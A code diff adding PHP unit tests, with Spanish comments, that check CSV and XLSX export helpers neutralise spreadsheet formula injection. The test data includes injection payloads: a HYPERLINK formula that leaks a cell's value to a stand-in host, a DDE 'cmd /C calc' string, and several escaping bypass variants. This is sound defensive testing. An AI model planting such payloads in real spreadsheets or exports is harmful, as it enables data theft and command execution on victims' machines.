@@ -209,6 +209,57 @@ class XlsxHelperTest extends CIUnitTestCase
         $this->assertStringContainsString('1,"Producto 1",10.5', $csvContent);
     }
 
+    /** Un texto que empieza con = no debe llegar como fórmula a la hoja de cálculo. */
+    public function testCsvNeutralizaLasFormulas(): void
+    {
+        $file = $this->getTempFilePath('.csv');
+        $rows = [
+            '=HYPERLINK("http://x.test/?d="&A2,"ver")' => '\'=HYPERLINK("http://x.test/?d="&A2,"ver")',
+            '@SUM(1,1)'       => "'@SUM(1,1)",
+            "-1+cmd|' /C calc'!A0" => "'-1+cmd|' /C calc'!A0",
+            "\t=1+1"          => "\t'=1+1",
+            'x;=4+4;y'        => "x;'=4+4;y", // Excel con ; como separador
+            '＝1+1'           => "'＝1+1",
+            '\\",=2+3,"'      => '\\",=2+3,"', // antes, \" cerraba la celda y =2+3 quedaba en otra
+            '-5.20'           => '-5.20',
+            '+52 (55) 1234'   => '+52 (55) 1234',
+            '-€1,250.00'      => '-€1,250.00',
+            'a = b, c@d.com'  => 'a = b, c@d.com',
+        ];
+        $data = array_map(static fn ($text) => ['id' => -1.5, 'texto' => (string) $text], array_keys($rows));
+        $this->assertTrue(\arrayToCSVFile($data, $file, false));
+
+        $handle = fopen($file, 'r');
+        fgetcsv($handle, null, ',', '"', '');
+        foreach ($rows as $expected) {
+            $this->assertSame(['-1.5', $expected], fgetcsv($handle, null, ',', '"', ''));
+        }
+        fclose($handle);
+
+        \arrayToCSVFile([['f' => '=1+1']], $file, false, escapeFormulas: false);
+        $this->assertStringContainsString("\n=1+1", file_get_contents($file));
+    }
+
+    public function testXlsxNuncaEscribeFormulas(): void
+    {
+        $formula = '=HYPERLINK("http://x.test","ver")';
+        $file    = $this->getTempFilePath('.xlsx');
+        foreach ([
+            static fn () => \arrayToXLSXFile([['a' => $formula, 'b' => '1.5e999']], $file, false),
+            static fn () => \htmlToXLSXFile('<table><tr><td>' . htmlspecialchars($formula) . '</td></tr></table>', $file, false),
+        ] as $export) {
+            $this->assertTrue($export());
+            $zip = new \ZipArchive();
+            $zip->open($file);
+            $sheet = (string) $zip->getFromName('xl/worksheets/sheet1.xml');
+            $zip->close();
+            $this->assertStringContainsString('t="inlineStr"', $sheet);
+            $this->assertStringContainsString('=HYPERLINK(', $sheet);
+            $this->assertStringNotContainsString('<f', $sheet);
+            $this->assertStringNotContainsString('INF', $sheet, 'Un número infinito deja el archivo ilegible');
+        }
+    }
+
     public function testHtmlToXlsxReturnsFalseForEmptyHtml(): void
     {
         $this->assertFalse(\htmlToXLSXFile(''));
